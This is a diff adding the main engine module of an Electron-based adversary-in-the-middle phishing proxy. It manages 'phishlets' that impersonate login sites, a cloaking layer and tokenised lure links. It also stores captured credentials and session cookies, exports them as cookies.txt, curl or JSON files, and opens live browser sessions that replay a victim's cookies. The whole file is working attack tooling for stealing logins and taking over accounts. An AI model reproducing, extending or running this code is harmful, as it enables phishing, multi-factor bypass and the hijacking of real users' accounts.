@@ -1,0 +1,354 @@
+'use strict';
+
+// Engine: the object the Electron main process owns. It holds the DB, the
+// phishlet loader, the proxy and the export helpers, so IPC handlers are thin
+// and the same object can be driven headlessly by the smoke scripts.
+
+const fs = require('fs');
+const path = require('path');
+const { EventEmitter } = require('events');
+const { shell } = require('electron');
+
+const { openDb } = require('./db');
+const { PhishletLoader, loadFile } = require('./phishlets/loader');
+const { ProxyServer, compilePhishlet } = require('./proxy/server');
+const { Cloak, LureStore } = require('./proxy/cloak');
+const { CookieJar, JarStore } = require('./proxy/cookies');
+const {
+  buildJsonExport, buildCookiesTxt, buildCurl, LiveSessionStore
+} = require('./export');
+
+class Engine extends EventEmitter {
+  constructor(options = {}) {
+    super();
+    this.root = options.root || path.resolve(__dirname, '..', '..');
+    this.dataDir = options.dataDir || path.join(this.root, 'data');
+    this.certDir = options.certDir || path.join(this.root, 'certs');
+    this.phishletDir = options.phishletDir || path.join(this.root, 'phishlets');
+    this.baseDomain = options.baseDomain || 'aitm.test';
+    this.httpsPort = options.httpsPort || 8443;
+    this.httpPort = options.httpPort || 8080;
+    this.db = null;
+    this.loader = null;
+    this.proxy = null;
+    this.live = null;
+    this.cloak = null;
+    this.lures = null;
+    this.started = false;
+    this.requests = [];
+    this.maxRequests = options.maxRequests || 500;
+    this.openExternal = options.openExternal || ((url) => shell.openExternal(url));
+  }
+
+  // ------------------------------------------------------------------ boot
+
+  async start() {
+    if (this.started) return this.status();
+    fs.mkdirSync(this.dataDir, { recursive: true });
+    fs.mkdirSync(this.certDir, { recursive: true });
+
+    this.db = openDb(path.join(this.dataDir, 'aitm.sqlite'));
+    this.db.setMeta('startedAt', Date.now());
+
+    this.lures = new LureStore({});
+    this.cloak = new Cloak({
+      lures: this.lures,
+      log: (type, detail) => this.emit('log', { type, ...detail })
+    });
+
+    this.loader = new PhishletLoader({
+      dir: this.phishletDir,
+      baseDomain: this.baseDomain,
+      compile: (doc) => compilePhishlet(doc),
+      onChange: (change) => this.onPhishletChange(change),
+      onError: (err) => this.emit('log', { type: 'phishlet-error', ...err })
+    });
+    this.loader.loadAll();
+    this.loader.watch();
+
+    const loaded = this.loader.report().loaded;
+    if (loaded.length === 0) {
+      this.emit('log', { type: 'warn', message: 'no phishlets loaded from ' + this.phishletDir });
+    }
+
+    this.proxy = new ProxyServer({
+      httpsPort: this.httpsPort,
+      httpPort: this.httpPort,
+      certDir: this.certDir,
+      db: this.db,
+      cloak: this.cloak,
+      phishlets: loaded,
+      log: (type, detail) => this.emit('log', { type, ...detail }),
+      onCapture: (capture) => this.onCapture(capture),
+      onResponse: (record) => this.onRequest(record)
+    });
+    this.proxy.addPhishlet = this.proxy.addPhishlet.bind(this.proxy);
+
+    this.live = new LiveSessionStore({ port: 0, host: '127.0.0.1' });
+    await this.live.start();
+
+    await this.proxy.start();
+    this.started = true;
+    this.emit('started', this.status());
+    return this.status();
+  }
+
+  async stop() {
+    if (!this.started) return;
+    this.started = false;
+    this.loader.unwatch();
+    await this.proxy.stop();
+    await this.live.stop();
+    this.db.close();
+    this.emit('stopped');
+  }
+
+  status() {
+    return {
+      started: this.started,
+      httpsPort: this.httpsPort,
+      httpPort: this.httpPort,
+      livePort: this.live ? this.live.port : null,
+      baseDomain: this.baseDomain,
+      dbKind: this.db ? this.db.kind : 'none',
+      storeFallback: this.db && this.db.fallbackReason ? this.db.fallbackReason : null,
+      phishlets: this.loader ? this.loader.names() : [],
+      sessions: this.db ? this.db.count() : 0,
+      certs: this.proxy ? this.proxy.ca.list() : [],
+      caFingerprint: this.proxy ? this.proxy.ca.fingerprint() : null
+    };
+  }
+
+  // -------------------------------------------------------------- phishlets
+
+  onPhishletChange(change) {
+    this.emit('log', { type: 'phishlets-changed', ...change });
+    const before = new Set((this.proxy.phishlets || []).map((p) => p.name));
+    for (const p of change.removed) this.proxy.removePhishlet(p);
+    for (const p of this.loader.report().loaded) this.proxy.addPhishlet(p);
+    this.emit('phishlets', this.loader.report());
+  }
+
+  listPhishlets() {
+    const report = this.loader.report();
+    return {
+      loaded: report.loaded.map((p) => ({
+        name: p.name,
+        baseDomain: p.baseDomain,
+        hosts: p.hosts.map((h) => ({
+          orig: h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain,
+          phish: h.phish_sub ? `${h.phish_sub}.${p.baseDomain}` : p.baseDomain,
+          landing: h.landing
+        })),
+        captureCount: p.capture.length,
+        authUrls: p.authUrls,
+        cloak: p.cloak
+      })),
+      errors: report.errors,
+      files: report.files
+    };
+  }
+
+  readPhishlet(name) {
+    const entry = this.loader.report().files.find((f) => f.name === name);
+    if (!entry) throw new Error(`unknown phishlet: ${name}`);
+    return { name, file: entry.file, text: fs.readFileSync(entry.file, 'utf8') };
+  }
+
+  // Writes through a temp file + rename so the watcher never reads a partial
+  // document. Validation runs first so an invalid edit can be refused.
+  savePhishlet(name, text) {
+    const entry = this.loader.report().files.find((f) => f.name === name);
+    if (!entry) throw new Error(`unknown phishlet: ${name}`);
+    const tmp = `${entry.file}.tmp`;
+    fs.writeFileSync(tmp, text, 'utf8');
+    try {
+      loadFile(tmp, { baseDomain: this.baseDomain });
+    } catch (err) {
+      fs.unlinkSync(tmp);
+      return { ok: false, error: err.message, pathName: err.pathName || '', detail: err.detail || err.message };
+    }
+    fs.renameSync(tmp, entry.file);
+    this.loader.loadAll();
+    this.onPhishletChange({ changed: path.basename(entry.file), added: [], removed: [] });
+    return { ok: true, phishlets: this.listPhishlets() };
+  }
+
+  createPhishlet(text) {
+    const doc = loadFileFromText(text, this.baseDomain);
+    const file = path.join(this.phishletDir, `${doc.name}.yaml`);
+    if (fs.existsSync(file)) return { ok: false, error: `${doc.name}.yaml already exists` };
+    fs.writeFileSync(file, text, 'utf8');
+    this.loader.loadAll();
+    this.onPhishletChange({ changed: path.basename(file), added: [doc.name], removed: [] });
+    return { ok: true, phishlets: this.listPhishlets() };
+  }
+
+  // ------------------------------------------------------------------ lures
+
+  createLure({ phishlet, path: lurePath = '/', label = '', maxUses = 0, ttlMs = 0 } = {}) {
+    if (!this.loader.get(phishlet)) throw new Error(`unknown phishlet: ${phishlet}`);
+    const token = this.lures.create({ label, target: lurePath, maxUses, ttlMs });
+    const phishHost = this.primaryHost(phishlet);
+    const base = `https://${phishHost}`;
+    return {
+      token,
+      label,
+      phishlet,
+      path: lurePath,
+      url: `${base}${lurePath}${lurePath.includes('?') ? '&' : '?'}l=${token}`,
+      maxUses,
+      ttlMs,
+      createdAt: Date.now()
+    };
+  }
+
+  listLures() {
+    return this.lures.list().map((l) => ({ ...l }));
+  }
+
+  revokeLure(token) {
+    return this.lures.revoke(token);
+  }
+
+  primaryHost(name) {
+    const p = this.loader.get(name);
+    if (!p) return this.baseDomain;
+    const first = p.hosts[0];
+    return first.phish_sub ? `${first.phish_sub}.${p.baseDomain}` : p.baseDomain;
+  }
+
+  // --------------------------------------------------------------- sessions
+
+  listSessions(limit = 200, offset = 0) {
+    return this.db.listSessions({ limit, offset }).map((s) => ({
+      ...s,
+      phishlet: s.phishlet,
+      hasCreds: s.creds_count > 0
+    }));
+  }
+
+  sessionDetail(id) {
+    const session = this.db.getSession(id);
+    if (!session) return null;
+    const latest = this.db.latestCookies(id);
+    const phishlet = this.loader.get(session.phishlet);
+    const creds = {};
+    for (const c of session.captures) {
+      if (c.kind === 'credential' && !(c.name in creds)) creds[c.name] = c.value;
+    }
+    return {
+      ...session,
+      credentials: creds,
+      latestCookies: latest,
+      phishletInfo: phishlet ? {
+        name: phishlet.name,
+        baseDomain: phishlet.baseDomain,
+        hosts: phishlet.hosts.map((h) => ({
+          orig: h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain,
+          phish: h.phish_sub ? `${h.phish_sub}.${phishlet.baseDomain}` : phishlet.baseDomain
+        }))
+      } : null
+    };
+  }
+
+  exportSession(id, format) {
+    const session = this.db.getSession(id);
+    if (!session) throw new Error(`unknown session: ${id}`);
+    const latest = this.db.latestCookies(id);
+    const cookies = latest ? latest.cookies : [];
+    const phishletDoc = this.loader.get(session.phishlet);
+    const phishletYaml = phishletDoc ? {
+      name: phishletDoc.name,
+      targetDomain: phishletDoc.baseDomain
+    } : null;
+
+    const primary = this.primaryHost(session.phishlet);
+    const targetUrl = `https://${primary}/`;
+
+    if (format === 'cookies.txt') {
+      return { format, filename: `session-${id.slice(0, 8)}-cookies.txt`, content: buildCookiesTxt(cookies, id) };
+    }
+    if (format === 'curl') {
+      return {
+        format,
+        filename: `session-${id.slice(0, 8)}.sh`,
+        content: buildCurl(cookies, { url: targetUrl, method: 'GET' })
+      };
+    }
+    if (format === 'json') {
+      const payload = buildJsonExport({
+        session,
+        phishlet: phishletYaml,
+        snapshot: latest,
+        cookies,
+        request: null
+      });
+      return { format, filename: `session-${id.slice(0, 8)}.json`, content: JSON.stringify(payload, null, 2) };
+    }
+    throw new Error(`unknown export format: ${format}`);
+  }
+
+  async openLiveSession(id) {
+    const session = this.db.getSession(id);
+    if (!session) throw new Error(`unknown session: ${id}`);
+    const latest = this.db.latestCookies(id);
+    if (!latest) throw new Error('session has no cookie snapshot yet');
+    const primary = this.primaryHost(session.phishlet);
+    const targetUrl = `https://${primary}/`;
+    const token = this.live.register({ cookies: latest.cookies, targetUrl, phishHost: primary });
+    const url = this.live.url(token);
+    this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
+    await this.openExternal(url);
+    return { url, target: targetUrl, cookieCount: latest.cookies.length, expiresInMs: this.live.ttlMs };
+  }
+
+  requestLog(limit = 200) {
+    return this.db.requestLog(limit);
+  }
+
+  recentRequests() {
+    return this.requests.slice(-100).reverse();
+  }
+
+  onRequest(record) {
+    this.requests.push({
+      at: record.at,
+      method: record.method,
+      host: record.host,
+      url: record.url,
+      status: record.status,
+      phishlet: record.phishlet,
+      sessionId: record.sessionId,
+      bytes: record.bytes,
+      ms: record.ms,
+      cloak: record.cloak || null
+    });
+    if (this.requests.length > this.maxRequests) this.requests.splice(0, this.requests.length - this.maxRequests);
+    this.emit('request', this.requests[this.requests.length - 1]);
+  }
+
+  onCapture(capture) {
+    this.emit('capture', capture);
+    this.emit('sessions', this.listSessions(50));
+  }
+}
+
+// Text -> validated document, reusing the loader's validator so the editor and
+// the filesystem take identical paths.
+function loadFileFromText(text, baseDomain) {
+  const yaml = require('js-yaml');
+  const { validateDocument } = require('./phishlets/loader');
+  let doc;
+  try {
+    doc = yaml.load(text, { schema: yaml.JSON_SCHEMA });
+  } catch (err) {
+    throw new Error(`yaml: ${err.message.split('\n')[0]}`);
+  }
+  if (!doc) throw new Error('document is empty');
+  if (baseDomain && doc.base_domain === undefined) doc.base_domain = baseDomain;
+  validateDocument(doc, '(editor)');
+  return doc;
+}
+
+module.exports = { Engine, loadFileFromText };
